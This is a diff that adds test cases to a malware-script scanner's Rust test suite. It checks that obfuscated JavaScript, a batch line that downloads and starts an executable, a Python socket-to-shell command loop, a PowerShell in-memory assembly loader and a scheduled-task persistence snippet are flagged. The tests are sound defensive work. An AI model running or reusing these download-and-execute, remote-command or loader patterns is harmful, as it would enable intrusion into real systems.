@@ -2346,6 +2346,19 @@ fn hidden_and_node_scripts_are_flagged() {
     let mut unreadable = b"var o = new ActiveXObject('Scripting.FileSystemObject'), p = '".to_vec();
     unreadable.extend([0xc3u8, 0xa9, b'k'].repeat(20_000));
     assert!(hit(&unreadable, ".js", runs));
+    let sums = |n: usize| "x=parseInt('1ab')/2+".repeat(n);
+    assert!(hit(sums(60).as_bytes(), ".js", made) && !hit(sums(20).as_bytes(), ".js", made));
+    assert!(hit("\\u0041".repeat(1200).as_bytes(), ".js", made) && !hit("\\u0441".repeat(1200).as_bytes(), ".js", made)); // Cyrillic text is fine
+    let junk = format!("{}eval(x)", "// Tandkdet obligates overen\n".repeat(1200));
+    assert!(hit(junk.as_bytes(), ".js", made) && !hit(junk.replace("eval(x)", "document.eval(x)").as_bytes(), ".js", made));
+    let map = format!("eval(x)\n//# sourceMappingURL=data:application/json;base64,{}", "eyJ2".repeat(10_000));
+    assert!(!hit(map.as_bytes(), ".js", made)); // a library's debug data is one long comment
+    let fetch = "@curl -o %temp%\\a.exe http://x/a.exe\nstart %temp%\\a.exe";
+    assert!(hit(fetch.as_bytes(), ".bat", "Downloads and runs") && !hit(fetch.replace("start ", "echo ").as_bytes(), ".bat", "Downloads and runs"));
+    let shell = "s=socket.socket(); s.connect(a); s.send(gethostname()); subprocess.run(s.recv(99), shell=True)";
+    assert!(hit(shell.as_bytes(), ".py", "Takes commands") && !hit(shell.replace("shell=True", "").as_bytes(), ".py", "Takes commands"));
+    let load = format!("$b=$w.DownloadData($u)\n{}[Reflection.Assembly]::Load($b)", "# note\n".repeat(60));
+    assert!(hit(load.as_bytes(), ".ps1", "into memory"));
     let node = "require('child_process'); https.get(u); fs.writeFileSync(p, d); 'schtasks /create /tn x'";
     assert!(hit(node.as_bytes(), ".js", "sets up a task") && !hit(node.replace("schtasks", "tasks").as_bytes(), ".js", "sets up a task"));
     assert!(hit(b"new ActiveXObject('x'); GetObject('winmgmts:').ExecQuery('Win32_Processor'); eval(c)", ".js", runs));
